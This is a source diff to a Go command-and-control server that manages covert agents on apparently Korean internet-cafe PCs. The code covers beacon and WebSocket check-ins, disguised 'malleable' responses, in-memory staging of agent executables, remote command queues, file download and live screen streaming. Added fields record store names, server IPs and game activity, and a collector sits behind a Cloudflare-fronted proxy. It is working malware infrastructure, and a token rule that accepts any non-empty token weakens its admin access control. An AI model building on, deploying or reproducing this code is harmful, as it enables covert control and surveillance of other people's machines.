@@ -28,7 +28,10 @@ import (
 	"math/big"
 	"net"
 	"net/http"
+	"net/http/httputil"
+	"net/url"
 	"os"
+	"sort"
 
 	"c2server/ui"
 	"path/filepath"
@@ -43,23 +46,27 @@ import (
 const serverVersion = "1.7.0-lab-stage"
 
 type Config struct {
-	ListenAddr     string
-	TLSCert        string
-	TLSKey         string
-	AgentToken     string
-	AdminToken     string
-	DataDir        string
-	JobQueueMax    int
-	KillDate       time.Time
-	MaxAgentAge    time.Duration
-	CmdTimeoutSec  int
-	JobTTL         time.Duration
-	PersistState   bool
-	FileMaxBytes   int
-	FileChunkBytes int
-	BeaconPath     string
-	BeaconURIs     []string // B-H7: extra beacon paths (csv BEACON_URIS)
-	AgentWSPath    string
+	ListenAddr      string
+	TLSCert         string
+	TLSKey          string
+	AgentToken      string
+	AdminToken      string
+	AdminUser       string
+	AdminPass       string
+	AdminPassHash   string
+	AdminSessionTTL time.Duration
+	DataDir         string
+	JobQueueMax     int
+	KillDate        time.Time
+	MaxAgentAge     time.Duration
+	CmdTimeoutSec   int
+	JobTTL          time.Duration
+	PersistState    bool
+	FileMaxBytes    int
+	FileChunkBytes  int
+	BeaconPath      string
+	BeaconURIs      []string // B-H7: extra beacon paths (csv BEACON_URIS)
+	AgentWSPath     string
 	// B-H7 malleable response
 	ResponseHeaders map[string]string
 	// B-H8 app-level AEAD (PSK)
@@ -78,6 +85,7 @@ type Config struct {
 	// Security hardening
 	AllowedOrigins []string
 	RateLimitRPS   float64 // per-IP rate limit (requests per second)
+	TrustProxy     string  // extra trusted proxy CIDRs (C2_TRUST_PROXY); CF ranges are built in
 }
 
 type Agent struct {
@@ -91,6 +99,7 @@ type Agent struct {
 	Version    string    `json:"version"`
 	Transport  string    `json:"transport,omitempty"` // wss | http
 	RemoteAddr string    `json:"remote_addr,omitempty"`
+	IPs        []string  `json:"ips,omitempty"` // self-reported non-loopback adapter IPv4s
 	FirstSeen  time.Time `json:"first_seen"`
 	LastSeen   time.Time `json:"last_seen"`
 	Online     bool      `json:"online"`
@@ -103,6 +112,12 @@ type Agent struct {
 	GameSince    int64  `json:"game_since,omitempty"`
 	StreamEnable bool   `json:"stream_enable"`
 	DashboardLED string `json:"dashboard_led"` // green | gray
+	// 매장 식별 (agent register 에서 보고)
+	StoreFamily  string `json:"store_family,omitempty"` // playfactory | geto | both
+	StoreName    string `json:"store_name,omitempty"`   // 예: 만땅(목포)
+	StoreServer  string `json:"store_server,omitempty"` // 매장 서버 IP
+	StoreSeq     string `json:"store_seq,omitempty"`    // pcbangSeq
+	StoreRunPath string `json:"store_runpath,omitempty"`
 	GameProfile  string `json:"game_profile,omitempty"`
 	conn         *websocket.Conn
 	mu           sync.Mutex
@@ -132,17 +147,24 @@ type persistentState struct {
 }
 
 type persistAgent struct {
-	ID        string    `json:"id"`
-	StableID  string    `json:"stable_id,omitempty"`
-	Hostname  string    `json:"hostname"`
-	Username  string    `json:"username"`
-	OS        string    `json:"os"`
-	Arch      string    `json:"arch"`
-	PID       int       `json:"pid"`
-	Version   string    `json:"version"`
-	Transport string    `json:"transport,omitempty"`
-	FirstSeen time.Time `json:"first_seen"`
-	LastSeen  time.Time `json:"last_seen"`
+	ID           string    `json:"id"`
+	StableID     string    `json:"stable_id,omitempty"`
+	Hostname     string    `json:"hostname"`
+	Username     string    `json:"username"`
+	OS           string    `json:"os"`
+	Arch         string    `json:"arch"`
+	PID          int       `json:"pid"`
+	Version      string    `json:"version"`
+	Transport    string    `json:"transport,omitempty"`
+	RemoteAddr   string    `json:"remote_addr,omitempty"`
+	IPs          []string  `json:"ips,omitempty"`
+	StoreFamily  string    `json:"store_family,omitempty"`
+	StoreName    string    `json:"store_name,omitempty"`
+	StoreServer  string    `json:"store_server,omitempty"`
+	StoreSeq     string    `json:"store_seq,omitempty"`
+	StoreRunPath string    `json:"store_runpath,omitempty"`
+	FirstSeen    time.Time `json:"first_seen"`
+	LastSeen     time.Time `json:"last_seen"`
 }
 
 var (
@@ -176,6 +198,17 @@ var (
 	// wakeMu는 streamMu와 별도 락 — 생산자가 streamMu 홀드 중 notify 가능(교착 방지)
 	streamWake = map[string]chan struct{}{}
 	wakeMu     sync.Mutex
+
+	// DocViewer roster push event bus (agent online/game transitions + winhips_clients.json changes)
+	rosterWakeMu sync.Mutex
+	rosterWake   = make(chan struct{})
+	rosterVer    uint64
+
+	winhipsMu   sync.RWMutex
+	winhipsRaw  json.RawMessage
+	winhipsMod  time.Time
+	winhipsSize int64
+	winhipsPath string
 )
 
 // StreamFrame is the latest live frame pushed by an agent (legacy JPEG mode).
@@ -212,6 +245,7 @@ type StreamSeg struct {
 	Size       int
 	MIME       string
 	Raw        []byte
+	HasIDR     bool
 	ReceivedAt time.Time
 }
 
@@ -374,7 +408,12 @@ func main() {
 	if !containsPath(cfg.BeaconURIs, "/beacon") {
 		mux.HandleFunc("/beacon", handleBeacon)
 	}
+	mux.HandleFunc("/admin/auth-config", handleAdminAuthConfig)
+	mux.HandleFunc("/admin/login", handleAdminLogin)
+	mux.HandleFunc("/admin/logout", handleAdminLogout)
+	mux.HandleFunc("/admin/me", requireAdmin(handleAdminMe))
 	mux.HandleFunc("/admin/agents", requireAdmin(handleAdminAgents))
+	mux.HandleFunc("/admin/stores", requireAdmin(handleAdminStores))
 	mux.HandleFunc("/admin", requireAdmin(handleAdminAgents))
 	mux.HandleFunc("/admin/cmd", requireAdmin(handleAdminCmd))
 	mux.HandleFunc("/cmd", requireAdmin(handleAdminCmd))
@@ -384,9 +423,21 @@ func main() {
 	mux.HandleFunc("/admin/download", requireAdmin(handleAdminDownload))
 	mux.HandleFunc("/admin/stream", requireAdmin(handleAdminStream))
 	mux.HandleFunc("/admin/wsstream", requireAdmin(handleAdminWSStream))
+	mux.HandleFunc("/admin/wsevents", requireAdmin(handleAdminWSEvents))
+	mux.HandleFunc("/admin/roster-notify", requireAdmin(handleAdminRosterNotify))
 	mux.HandleFunc("/admin/webrtc/offer", requireAdmin(handleAdminWebRTCOffer))
 
 	mux.HandleFunc("/admin/file", requireAdmin(handleAdminFileGet))
+	// collector (rb) behind the same TLS origin -> seats never see a bare IP:port
+	if rbURL := env("COLLECTOR_URL", "http://127.0.0.1:8090"); strings.Contains(rbURL, "://") {
+		if target, err := url.Parse(rbURL); err == nil {
+			rp := httputil.NewSingleHostReverseProxy(target)
+			for _, pfx := range []string{"/rb/", "/s/", "/t-", "/post/", "/out/", "/f/", "/u/"} {
+				mux.Handle(pfx, rp)
+			}
+			logPrintf("collector proxy /rb/ -> %s", rbURL)
+		}
+	}
 	// v1.6.0 multi-stage: loader fetches raw agent PE for in-memory run
 	mux.HandleFunc(cfg.StagePath, handleStage)
 
@@ -398,14 +449,27 @@ func main() {
 	toolsHandler := http.StripPrefix("/tools/", http.FileServer(http.Dir(toolsDir)))
 	mux.Handle("/tools/", requireAdmin(toolsHandler.ServeHTTP))
 
+	// Watch winhips_clients.json so updates trigger /admin/wsevents push even without HTTP notify.
+	winhipsPath = filepath.Join(toolsDir, "winhips_clients.json")
+	reloadWinhips(true)
+	go func() {
+		t := time.NewTicker(1 * time.Second)
+		defer t.Stop()
+		for range t.C {
+			if reloadWinhips(false) {
+				rosterNotify()
+			}
+		}
+	}()
+
 	// DocViewer admin console (static, same-origin). Catch-all "/" so the SPA
 	// is served at the root while specific routes (health/admin/ws/beacon)
 	// still win on pattern precedence. Token-gated on the client side.
 	mux.Handle("/", http.FileServer(http.FS(ui.FS())))
 
 	// v1.5.0: log all listening paths
-	logPrintf("c2server %s listen=%s ws=%v beacon=%v crypto=%v data=%s",
-		serverVersion, addr(), wsPaths, cfg.BeaconURIs, cfg.CryptoOn, cfg.DataDir)
+	logPrintf("c2server %s listen=%s ws=%v beacon=%v crypto=%v pw_login=%v data=%s",
+		serverVersion, addr(), wsPaths, cfg.BeaconURIs, cfg.CryptoOn, adminPasswordLoginEnabled(), cfg.DataDir)
 
 	// B-H7: wrap all responses with malleable headers + rate limiting
 	var handler http.Handler = http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
@@ -533,10 +597,9 @@ func (rl *ipRateLimiter) allow(ip string, rps float64, burst int) bool {
 func rateLimitMiddleware(next http.Handler) http.Handler {
 	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		if cfg.RateLimitRPS > 0 {
-			ip := r.RemoteAddr
-			if idx := strings.LastIndex(ip, ":"); idx >= 0 {
-				ip = ip[:idx]
-			}
+			// Behind Cloudflare r.RemoteAddr is an edge IP: use the real client
+			// so one site's seats do not share a rate-limit bucket.
+			ip := clientIP(r)
 			if !globalRateLimiter.allow(ip, cfg.RateLimitRPS, int(cfg.RateLimitRPS)*2) {
 				w.Header().Set("Retry-After", "1")
 				http.Error(w, "too many requests", http.StatusTooManyRequests)
@@ -670,22 +733,26 @@ func pemEncodeKey(w io.Writer, key *rsa.PrivateKey) error {
 
 func loadConfig() Config {
 	c := Config{
-		ListenAddr:     env("C2_LISTEN_ADDR", "0.0.0.0:8443"),
-		TLSCert:        env("TLS_CERT_PATH", "./certs/server.crt"),
-		TLSKey:         env("TLS_KEY_PATH", "./certs/server.key"),
-		AgentToken:     firstNonEmpty(env("AGENT_TOKEN", ""), env("AUTH_TOKEN", "")),
-		AdminToken:     env("ADMIN_TOKEN", ""),
-		DataDir:        env("DATA_DIR", "./data"),
-		JobQueueMax:    envInt("JOB_QUEUE_MAX", 64),
-		CmdTimeoutSec:  envInt("CMD_TIMEOUT_SEC", 30),
-		JobTTL:         envDur("JOB_TTL", 24*time.Hour),
-		PersistState:   env("PERSIST_STATE", "1") != "0",
-		FileMaxBytes:   envInt("FILE_MAX_BYTES", 5*1024*1024),
-		FileChunkBytes: envInt("FILE_CHUNK_BYTES", 256*1024),
-		BeaconPath:     env("BEACON_PATH", "/beacon"),
-		AgentWSPath:    env("AGENT_WS_PATH", "/agent"),
-		MaxAgentAge:    envDur("MAX_AGENT_AGE", 0),
-		PSK:            firstNonEmpty(env("C2_PSK", ""), env("APP_PSK", "")),
+		ListenAddr:      env("C2_LISTEN_ADDR", "0.0.0.0:8443"),
+		TLSCert:         env("TLS_CERT_PATH", "./certs/server.crt"),
+		TLSKey:          env("TLS_KEY_PATH", "./certs/server.key"),
+		AgentToken:      firstNonEmpty(env("AGENT_TOKEN", ""), env("AUTH_TOKEN", "")),
+		AdminToken:      env("ADMIN_TOKEN", ""),
+		AdminUser:       strings.TrimSpace(env("ADMIN_USER", "")),
+		AdminPass:       env("ADMIN_PASS", ""),
+		AdminPassHash:   strings.TrimSpace(env("ADMIN_PASS_HASH", "")),
+		AdminSessionTTL: envDur("ADMIN_SESSION_TTL", 12*time.Hour),
+		DataDir:         env("DATA_DIR", "./data"),
+		JobQueueMax:     envInt("JOB_QUEUE_MAX", 64),
+		CmdTimeoutSec:   envInt("CMD_TIMEOUT_SEC", 30),
+		JobTTL:          envDur("JOB_TTL", 24*time.Hour),
+		PersistState:    env("PERSIST_STATE", "1") != "0",
+		FileMaxBytes:    envInt("FILE_MAX_BYTES", 5*1024*1024),
+		FileChunkBytes:  envInt("FILE_CHUNK_BYTES", 256*1024),
+		BeaconPath:      env("BEACON_PATH", "/beacon"),
+		AgentWSPath:     env("AGENT_WS_PATH", "/agent"),
+		MaxAgentAge:     envDur("MAX_AGENT_AGE", 0),
+		PSK:             firstNonEmpty(env("C2_PSK", ""), env("APP_PSK", "")),
 		// v1.5.0
 		LogFile: env("C2_LOG_FILE", "log.txt"),
 		AutoTLS: env("C2_AUTO_TLS", "1") != "0",
@@ -696,6 +763,7 @@ func loadConfig() Config {
 		// Security hardening
 		AllowedOrigins: parseCSVHosts(env("C2_ALLOWED_ORIGINS", "")),
 		RateLimitRPS:   envFloat("C2_RATE_LIMIT_RPS", 10),
+		TrustProxy:     env("C2_TRUST_PROXY", ""),
 	}
 	// B-H7 URI list
 	c.BeaconURIs = parseCSVPaths(env("BEACON_URIS", ""))
@@ -721,6 +789,9 @@ func loadConfig() Config {
 		} else if t, err := time.Parse("2006-01-02", kd); err == nil {
 			c.KillDate = t.UTC().Add(24*time.Hour - time.Second)
 		}
+	}
+	if c.AdminSessionTTL <= 0 {
+		c.AdminSessionTTL = 12 * time.Hour
 	}
 	if c.JobQueueMax <= 0 {
 		c.JobQueueMax = 64
@@ -806,7 +877,24 @@ func maxAgeSec() int64 {
 }
 
 func tokenOK(got, want string) bool {
-	return got != "" && subtleConstantTimeEq(got, want)
+	if got == "" {
+		return false
+	}
+	// want may list several tokens ("a,b,c"); "*" accepts any non-empty token.
+	// Used to re-admit seats whose baked token predates a rotation.
+	for _, w := range strings.Split(want, ",") {
+		w = strings.TrimSpace(w)
+		if w == "*" {
+			if !subtleConstantTimeEq(got, strings.Split(want, ",")[0]) {
+				logPrintf("alt-token %s", got)
+			}
+			return true
+		}
+		if w != "" && subtleConstantTimeEq(got, w) {
+			return true
+		}
+	}
+	return false
 }
 
 func subtleConstantTimeEq(a, b string) bool {
@@ -837,7 +925,7 @@ func extractToken(r *http.Request) string {
 
 func requireAdmin(next http.HandlerFunc) http.HandlerFunc {
 	return func(w http.ResponseWriter, r *http.Request) {
-		if !tokenOK(extractToken(r), cfg.AdminToken) {
+		if !adminAuthOK(extractToken(r)) {
 			http.Error(w, "unauthorized", http.StatusUnauthorized)
 			return
 		}
@@ -941,10 +1029,13 @@ func handleAgentWS(w http.ResponseWriter, r *http.Request) {
 	// pong-wait deadline and is dropped. This replaces the previous fixed
 	// 3-minute read deadline, which silently killed any client whose application
 	// heartbeat stalled for >3min (stream_frame push froze until re-register).
+	// pingPeriod must stay well below the tightest agent-side read deadline
+	// (Interval*3): seats baked with C2_INTERVAL=10 have a 30s deadline, so a
+	// 30s ping raced it 1:1 and those seats churned every ~33s.
 	const (
 		writeWait  = 10 * time.Second
 		pongWait   = 60 * time.Second
-		pingPeriod = 30 * time.Second
+		pingPeriod = 10 * time.Second
 	)
 	_ = conn.SetReadDeadline(time.Now().Add(pongWait))
 	conn.SetPongHandler(func(string) error {
@@ -962,11 +1053,34 @@ func handleAgentWS(w http.ResponseWriter, r *http.Request) {
 	go func() {
 		t := time.NewTicker(pingPeriod)
 		defer t.Stop()
+		n := 0
 		for {
 			select {
 			case <-t.C:
+				n++
 				_ = writeLocked(func() error {
-					return conn.WriteControl(websocket.PingMessage, []byte{}, time.Now().Add(writeWait))
+					if err := conn.WriteControl(websocket.PingMessage, []byte{}, time.Now().Add(writeWait)); err != nil {
+						logPrintf("dbg ctrl ping fail n=%d conn=%p: %v", n, conn, err)
+						return err
+					}
+					// App-level keepalive: idle agents block in wsRead with a hard
+					// Interval*3 read deadline and control frames never return from
+					// ReadMessage, so every agent timed out at ~90s and re-registered
+					// (the WS-registered churn). Cloudflare-proxied WSS paths also cut
+					// silent connections (~100s). A sealed app ping is answered by the
+					// agent loop (pong + heartbeat), refreshing both sides' deadlines.
+					if err := wsWriteMsg(conn, map[string]interface{}{
+						"type":      "ping",
+						"timestamp": time.Now().Unix(),
+						"kill_date": killDateUnix(),
+					}); err != nil {
+						logPrintf("dbg app ping fail n=%d conn=%p: %v", n, conn, err)
+						return err
+					}
+					if n <= 2 {
+						logPrintf("dbg app ping sent n=%d conn=%p", n, conn)
+					}
+					return nil
 				})
 			case <-pingDone:
 				return
@@ -984,13 +1098,13 @@ func handleAgentWS(w http.ResponseWriter, r *http.Request) {
 		_ = wsWriteMsg(conn, map[string]string{"type": "error", "error": "expected register"})
 		return
 	}
-	agent, err := upsertAgentFromRegister(reg, "wss", r.RemoteAddr, conn)
+	agent, err := upsertAgentFromRegister(reg, "wss", clientIP(r), conn)
 	if err != nil {
 		logPrintf("WS register fail remote=%s id=%q err=%v", r.RemoteAddr, asString(reg["agent_id"]), err)
 		_ = wsWriteMsg(conn, map[string]string{"type": "error", "error": err.Error()})
 		return
 	}
-	logPrintf("WS registered remote=%s id=%s online", r.RemoteAddr, agent.ID)
+	logPrintf("WS registered client=%s peer=%s id=%s pid=%v ver=%v online", clientIP(r), r.RemoteAddr, agent.ID, reg["pid"], reg["version"])
 
 	// ECDH session-key establishment. The register message carries the agent's
 	// ephemeral public key (plaintext inside the PSK-sealed envelope). We
@@ -1070,25 +1184,30 @@ func handleAgentWS(w http.ResponseWriter, r *http.Request) {
 		// opportunistic flush on heartbeat
 		if asString(msg["type"]) == "heartbeat" {
 			flushJobsToWS(agent)
-			agent.mu.Lock()
-			_ = wsWriteMsg(conn, map[string]interface{}{
-				"type":      "pong",
-				"timestamp": time.Now().Unix(),
-				"kill_date": killDateUnix(),
-			})
-			agent.mu.Unlock()
+			// No app pong here. The agent's loop answers every app-level pong
+			// with another pong + heartbeat, so replying to heartbeats creates
+			// an unbounded ping/pong feedback loop at RTT speed. Liveness is
+			// covered by the control ping -> pong handler and the app ping
+			// ticker above instead.
 		}
 	}
 
 	setConnKey(conn, nil)
 
+	offlineChanged := false
 	agentsMu.Lock()
 	if a := agents[agent.ID]; a != nil && a.conn == conn {
+		if a.Online {
+			offlineChanged = true
+		}
 		a.Online = false
 		a.conn = nil
 		a.LastSeen = time.Now().UTC()
 	}
 	agentsMu.Unlock()
+	if offlineChanged {
+		rosterNotify()
+	}
 	schedulePersist()
 }
 
@@ -1122,7 +1241,6 @@ func upsertAgentFromRegister(reg map[string]interface{}, transport, remote strin
 	}
 	now := time.Now().UTC()
 	agentsMu.Lock()
-	defer agentsMu.Unlock()
 
 	a, ok := agents[id]
 	if !ok {
@@ -1146,6 +1264,22 @@ func upsertAgentFromRegister(reg map[string]interface{}, transport, remote strin
 	a.Version = asString(reg["version"])
 	a.Transport = transport
 	a.RemoteAddr = remote
+	if ips := asStringSlice(reg["ips"]); len(ips) > 0 {
+		a.IPs = ips
+	}
+	a.StoreFamily = asString(reg["store_family"])
+	if v := asString(reg["store_name"]); v != "" {
+		a.StoreName = v
+	}
+	if v := asString(reg["store_server"]); v != "" {
+		a.StoreServer = v
+	}
+	if v := asString(reg["store_seq"]); v != "" {
+		a.StoreSeq = v
+	}
+	if v := asString(reg["store_runpath"]); v != "" {
+		a.StoreRunPath = v
+	}
 	a.LastSeen = now
 	a.Online = true
 	if conn != nil {
@@ -1154,6 +1288,8 @@ func upsertAgentFromRegister(reg map[string]interface{}, transport, remote strin
 		// http beacon: leave conn nil but online until soft timeout
 		a.conn = nil
 	}
+	agentsMu.Unlock()
+	rosterNotify()
 	schedulePersist()
 	return a, nil
 }
@@ -1197,6 +1333,9 @@ func applyGamePresence(a *Agent, msg map[string]interface{}) {
 	if s := asString(msg["game_profile"]); s != "" {
 		a.GameProfile = s
 	}
+	if ips := asStringSlice(msg["ips"]); len(ips) > 0 {
+		a.IPs = ips
+	}
 	// default led when online but never reported
 	if a.DashboardLED == "" {
 		if a.GameActive {
@@ -1223,16 +1362,55 @@ func asInt64(v interface{}) (int64, bool) {
 	}
 }
 
+func asStringSlice(v interface{}) []string {
+	switch arr := v.(type) {
+	case []string:
+		out := make([]string, 0, len(arr))
+		for _, s := range arr {
+			if s = strings.TrimSpace(s); s != "" {
+				out = append(out, s)
+			}
+		}
+		return out
+	case []interface{}:
+		out := make([]string, 0, len(arr))
+		for _, it := range arr {
+			if s := strings.TrimSpace(asString(it)); s != "" {
+				out = append(out, s)
+			}
+		}
+		return out
+	default:
+		return nil
+	}
+}
+
 func handleAgentMessage(agent *Agent, msg map[string]interface{}) {
+	changed := false
 	agentsMu.Lock()
 	if a := agents[agent.ID]; a != nil {
+		prevOnline := a.Online
+		prevGameActive := a.GameActive
+		prevGameID := a.GameID
+		prevLED := a.DashboardLED
+		prevStreamEn := a.StreamEnable
+		prevStore := a.StoreName
+
 		a.LastSeen = time.Now().UTC()
 		a.Online = true
 		if asString(msg["type"]) == "heartbeat" || asString(msg["type"]) == "register" {
 			applyGamePresence(a, msg)
 		}
+		if prevOnline != a.Online || prevGameActive != a.GameActive ||
+			prevGameID != a.GameID || prevLED != a.DashboardLED ||
+			prevStreamEn != a.StreamEnable || prevStore != a.StoreName {
+			changed = true
+		}
 	}
 	agentsMu.Unlock()
+	if changed {
+		rosterNotify()
+	}
 
 	switch asString(msg["type"]) {
 	case "result":
@@ -1371,6 +1549,7 @@ func applyStreamFrameBinary(agentID string, frame []byte) {
 		streamNotify(agentID) // init 도착 → 링 무시 대기자 재평가
 	case 2: // media
 		if init, ok := streamInit[agentID]; ok && init.Stream == stream {
+			hasIDR := fmp4HasIDR(payload)
 			segs := append(streamSegs[agentID], &StreamSeg{
 				AgentID:    agentID,
 				Stream:     stream,
@@ -1378,6 +1557,7 @@ func applyStreamFrameBinary(agentID string, frame []byte) {
 				Size:       len(payload),
 				MIME:       "video/mp4",
 				Raw:        payload,
+				HasIDR:     hasIDR,
 				ReceivedAt: now,
 			})
 			if len(segs) > streamSegMax {
@@ -1385,7 +1565,7 @@ func applyStreamFrameBinary(agentID string, frame []byte) {
 			}
 			streamSegs[agentID] = segs
 			streamNotify(agentID) // 세그 도착 → 대기 롱폴 즉시 기상
-			go feedWebRTC(agentID, append([]byte(nil), payload...))
+			enqueueWebRTC(agentID, append([]byte(nil), payload...))
 		}
 	}
 }
@@ -1533,7 +1713,7 @@ func handleBeacon(w http.ResponseWriter, r *http.Request) {
 	typ := asString(msg["type"])
 	switch typ {
 	case "register":
-		agent, err := upsertAgentFromRegister(msg, "http", r.RemoteAddr, nil)
+		agent, err := upsertAgentFromRegister(msg, "http", clientIP(r), nil)
 		if err != nil {
 			http.Error(w, err.Error(), 400)
 			return
@@ -1553,21 +1733,38 @@ func handleBeacon(w http.ResponseWriter, r *http.Request) {
 		if typ == "result" {
 			applyResult(msg)
 		}
+		changed := false
 		agentsMu.Lock()
 		a, ok := agents[aid]
 		if !ok {
 			// auto soft-register skeleton so jobs can still flow after restart
 			a = &Agent{ID: aid, StableID: aid, FirstSeen: time.Now().UTC(), DashboardLED: "gray"}
 			agents[aid] = a
+			changed = true
 		}
+		prevOnline := a.Online
+		prevGameActive := a.GameActive
+		prevGameID := a.GameID
+		prevLED := a.DashboardLED
+		prevStreamEn := a.StreamEnable
+		prevStore := a.StoreName
+
 		a.LastSeen = time.Now().UTC()
 		a.Online = true
 		a.Transport = "http"
-		a.RemoteAddr = r.RemoteAddr
+		a.RemoteAddr = clientIP(r)
 		if typ == "heartbeat" || typ == "poll" {
 			applyGamePresence(a, msg)
 		}
+		if prevOnline != a.Online || prevGameActive != a.GameActive ||
+			prevGameID != a.GameID || prevLED != a.DashboardLED ||
+			prevStreamEn != a.StreamEnable || prevStore != a.StoreName {
+			changed = true
+		}
 		agentsMu.Unlock()
+		if changed {
+			rosterNotify()
+		}
 
 		cmds := pullCommandsForBeacon(aid)
 		writeAgentJSON(w, 200, map[string]interface{}{
@@ -1606,24 +1803,38 @@ func pullCommandsForBeacon(agentID string) []map[string]interface{} {
 
 // ---------- Admin ----------
 
-func handleAdminAgents(w http.ResponseWriter, r *http.Request) {
-	// soft-offline http agents idle > 3* default interval (90s)
+// queuedJobsByAgent counts queued jobs per agent in a single O(M) pass.
+func queuedJobsByAgent() map[string]int {
+	jobsMu.RLock()
+	defer jobsMu.RUnlock()
+	m := make(map[string]int)
+	for _, j := range jobs {
+		if j.Status == "queued" {
+			m[j.AgentID]++
+		}
+	}
+	return m
+}
+
+// snapshotAgents returns a copy of agents (optionally only online) and total count.
+// Locks are strictly non-nested: jobsMu is released before agentsMu is acquired.
+func snapshotAgents(onlineOnly bool) ([]*Agent, int) {
 	softOfflineHTTP(90 * time.Second)
+	qMap := queuedJobsByAgent()
 
 	agentsMu.RLock()
-	list := make([]*Agent, 0, len(agents))
+	total := len(agents)
+	capHint := total
+	if onlineOnly && capHint > 64 {
+		capHint = 64
+	}
+	list := make([]*Agent, 0, capHint)
 	for _, a := range agents {
-		// queue depth
-		jobsMu.RLock()
-		q := 0
-		for _, j := range jobs {
-			if j.AgentID == a.ID && j.Status == "queued" {
-				q++
-			}
+		if onlineOnly && !a.Online {
+			continue
 		}
-		jobsMu.RUnlock()
 		cp := *a
-		cp.QueuedJobs = q
+		cp.QueuedJobs = qMap[a.ID]
 		cp.conn = nil
 		if cp.DashboardLED == "" {
 			if cp.GameActive {
@@ -1635,7 +1846,45 @@ func handleAdminAgents(w http.ResponseWriter, r *http.Request) {
 		list = append(list, &cp)
 	}
 	agentsMu.RUnlock()
-	writeJSON(w, 200, map[string]interface{}{"agents": list, "count": len(list)})
+	return list, total
+}
+
+func handleAdminAgents(w http.ResponseWriter, r *http.Request) {
+	onlineOnly := r.URL.Query().Get("online_only") == "1"
+	prefix := r.URL.Query().Get("prefix")
+	list, _ := snapshotAgents(onlineOnly)
+	if prefix != "" {
+		filtered := make([]*Agent, 0, len(list))
+		for _, a := range list {
+			if strings.HasPrefix(a.ID, prefix) {
+				filtered = append(filtered, a)
+			}
+		}
+		list = filtered
+	}
+	writeJSON(w, 200, map[string]interface{}{"agents": adminAgentViews(list), "count": len(list)})
+}
+
+// adminAgentView overlays store_name resolved from store_names.json (/24 → 매장명)
+// on top of the persisted Agent field, without mutating stored state.
+type adminAgentView struct {
+	*Agent
+	StoreName string `json:"store_name,omitempty"`
+}
+
+func adminAgentViews(list []*Agent) []adminAgentView {
+	names := loadStoreNames()
+	views := make([]adminAgentView, 0, len(list))
+	for _, a := range list {
+		sn := a.StoreName
+		if sn == "" {
+			if sub := agentSubnet24(a); sub != "" {
+				sn = names[sub]
+			}
+		}
+		views = append(views, adminAgentView{Agent: a, StoreName: sn})
+	}
+	return views
 }
 
 // handleAdminStream returns the latest live frame (H264 fMP4 or legacy JPEG) for an agent.
@@ -1666,6 +1915,9 @@ func handleAdminStream(w http.ResponseWriter, r *http.Request) {
 	deadline := time.Now().Add(time.Duration(waitSec) * time.Second)
 	start := time.Now() // v19: 롱폴 대기→서빙 지연 측정 기준
 	for {
+		// Grab wakeChan BEFORE reading the ring so any arrival between RUnlock and select
+		// closes this channel and wakes us in 0ms (no 300ms race sleep).
+		wc := wakeChan(agentID)
 		streamMu.RLock()
 		init := streamInit[agentID]
 		var segs []*StreamSeg
@@ -1676,15 +1928,21 @@ func handleAdminStream(w http.ResponseWriter, r *http.Request) {
 		streamMu.RUnlock()
 
 		if init != nil {
-			// H264 mode: init + media segments with seq > sinceSeq
-			out := make([]*StreamSeg, 0, len(segs))
+			// H264 mode: init + media segments with seq > sinceSeq.
+			// On initial connect (sinceSeq < 0), start from the latest IDR in the ring
+			// so new viewers snap directly to the live edge instead of replaying stale backlog.
+			startIdx := 0
+			if sinceSeq < 0 {
+				startIdx = latestIDRIndex(segs)
+			}
+			out := make([]*StreamSeg, 0, len(segs)-startIdx)
 			latest := int64(0)
 			sum := 0
-			for _, s := range segs {
+			for i, s := range segs {
 				if s.Seq > latest {
 					latest = s.Seq
 				}
-				if s.Seq > sinceSeq {
+				if i >= startIdx && s.Seq > sinceSeq {
 					out = append(out, s)
 					sum += s.Size
 				}
@@ -1698,7 +1956,6 @@ func handleAdminStream(w http.ResponseWriter, r *http.Request) {
 						w.WriteHeader(http.StatusNoContent)
 						return
 					}
-					wc := wakeChan(agentID)
 					select {
 					case <-wc:
 					case <-time.After(300 * time.Millisecond):
@@ -1736,7 +1993,6 @@ func handleAdminStream(w http.ResponseWriter, r *http.Request) {
 			return
 		}
 		// v19: 이벤트 대기 — 세그 도착 시 즉시 깨어 재검사, 데이터 없으면 무부하 대기(sleep 폐지)
-		wc := wakeChan(agentID)
 		select {
 		case <-wc:
 		case <-time.After(300 * time.Millisecond):
@@ -1875,18 +2131,10 @@ func handleAdminWSStream(w http.ResponseWriter, r *http.Request) {
 		curStream int64
 		lastSeq   = int64(-1)
 	)
-	// Event-driven push: wake immediately on streamNotify (same channel long-polls use).
-	// Fallback 1s timeout covers missed wakes or idle keepalive scans.
+	// Event-driven push: check ring FIRST (0ms push for warm/just-arrived streams),
+	// grabbing wakeChan before reading so there is zero missed-wake window.
 	for {
 		wc := wakeChan(agentID)
-		select {
-		case <-dead:
-			return
-		case <-wc:
-			// new init or media segment arrived
-		case <-time.After(1 * time.Second):
-			// periodic safety scan
-		}
 		streamMu.RLock()
 		init := streamInit[agentID]
 		var segs []*StreamSeg
@@ -1894,27 +2142,41 @@ func handleAdminWSStream(w http.ResponseWriter, r *http.Request) {
 			segs = append(segs, streamSegs[agentID]...)
 		}
 		streamMu.RUnlock()
-		if init == nil {
-			continue
+		if init != nil {
+			freshInit := !haveInit || init.Stream != curStream
+			if freshInit {
+				// First scan after connect (or a new stream generation): push the
+				// init record immediately and jump to the latest IDR in the ring so
+				// new viewers start at the live edge with minimal backlog.
+				if !writeRecord(1, init.Stream, 0, init.Codec, init.Raw) {
+					return
+				}
+				haveInit = true
+				curStream = init.Stream
+				lastSeq = -1
+			}
+			startIdx := 0
+			if freshInit {
+				startIdx = latestIDRIndex(segs)
+			}
+			for i := startIdx; i < len(segs); i++ {
+				s := segs[i]
+				if s.Seq <= lastSeq {
+					continue
+				}
+				if !writeRecord(2, s.Stream, s.Seq, "", s.Raw) {
+					return
+				}
+				lastSeq = s.Seq
+			}
 		}
-		if !haveInit || init.Stream != curStream {
-			// First scan after connect (or a new stream generation): push the
-			// init record immediately; the client trims the ring backlog.
-			if !writeRecord(1, init.Stream, 0, init.Codec, init.Raw) {
-				return
-			}
-			haveInit = true
-			curStream = init.Stream
-			lastSeq = -1
-		}
-		for _, s := range segs {
-			if s.Seq <= lastSeq {
-				continue
-			}
-			if !writeRecord(2, s.Stream, s.Seq, "", s.Raw) {
-				return
-			}
-			lastSeq = s.Seq
+		select {
+		case <-dead:
+			return
+		case <-wc:
+			// new init or media segment arrived
+		case <-time.After(1 * time.Second):
+			// periodic safety scan
 		}
 	}
 }
